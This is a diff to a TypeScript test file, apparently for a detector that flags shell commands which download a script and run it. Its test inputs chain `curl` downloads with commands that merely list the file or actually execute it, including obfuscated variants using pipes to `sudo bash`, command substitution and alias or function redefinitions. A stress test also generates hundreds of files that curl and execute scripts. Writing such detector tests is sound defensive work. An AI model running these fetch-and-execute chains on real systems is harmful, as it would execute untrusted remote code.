@@ -209,6 +209,14 @@ test("a file name is only a run when a command starts it", () => {
   assert.equal(ran("; ls é.sh", "é.sh"), false);
 });
 
+test("a script that is only listed beside another one is not run", () => {
+  const ran = (after: string) => readShell(`curl -o a.sh https://x.invalid/a.sh${after}`).some((s) => s.kind === "download-and-run");
+  const listed = ["; ls b.sh a.sh", " && ls -l install.sh a.sh", "\nsha256sum old.sh a.sh", "; rm -f b.sh a.sh", "; sudo ls /x/b.sh /y/a.sh", "; git add b.sh a.sh", "; ls my-node a.sh", "\ncat b.sh a.sh | grep -c x | wc -l", `; ls ${"x ".repeat(1500)}b.sh a.sh`, `; ls${" a.sh".repeat(40)}`];
+  for (const after of listed) assert.equal(ran(after), false, after.slice(0, 80));
+  const run = ["; ls b.sh a.sh; sh a.sh", "; ./b.sh a.sh", "; bash b.sh a.sh", "; chmod +x b.sh a.sh", "; ls $(sh a.sh)", "; ls `sh a.sh`", "; ls <(sh a.sh)", "; ls b.sh && a.sh", "; sudo ./b.sh a.sh", '; ls "$(./b.sh a.sh)"', "; ls x & sh a.sh", "\ncat b.sh a.sh | sh", "\ncat b.sh a.sh | tail -5 | sudo bash", "\ncat b.sh a.sh > >(sh)", "; xargs b.sh a.sh", "; alias ls=sh; ls b.sh a.sh", "; ls() { sh $2; }; ls b.sh a.sh", `; ls${" a.sh".repeat(40)}; sh a.sh`];
+  for (const after of run) assert.equal(ran(after), true, after.slice(0, 80));
+});
+
 test("hundreds of files that each save and run files", async () => {
   const start = Date.now();
   const files = (run: string) => Object.fromEntries(Array.from({ length: 700 }, (_, i) => [`m${i}.js`, `${HEAD}${times(20, (n) => `cp.execSync("curl -o /tmp/x/f${i}_${n}.sh https://x.invalid/a");`)}\ncp.execSync("${run} /tmp/x/f${(i + 1) % 700}_3.sh");`]));
